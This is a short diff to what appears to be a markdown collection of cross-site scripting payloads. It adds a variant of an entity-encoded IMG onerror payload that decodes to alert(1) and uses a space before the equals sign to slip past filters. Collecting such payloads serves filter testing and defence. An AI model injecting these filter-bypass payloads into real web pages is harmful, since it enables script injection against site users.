@@ -141,6 +141,7 @@ https://www.w3.org/TR/html52/single-page.html
 
 ```html
 <IMG SRC=1 ONERROR=&#X61;&#X6C;&#X65;&#X72;&#X74;(1)>
+<IMG SRC=1 ONERROR =&#X61;&#X6C;&#X65;&#X72;&#X74;(1)>
 ```
 ## Just for fun
 
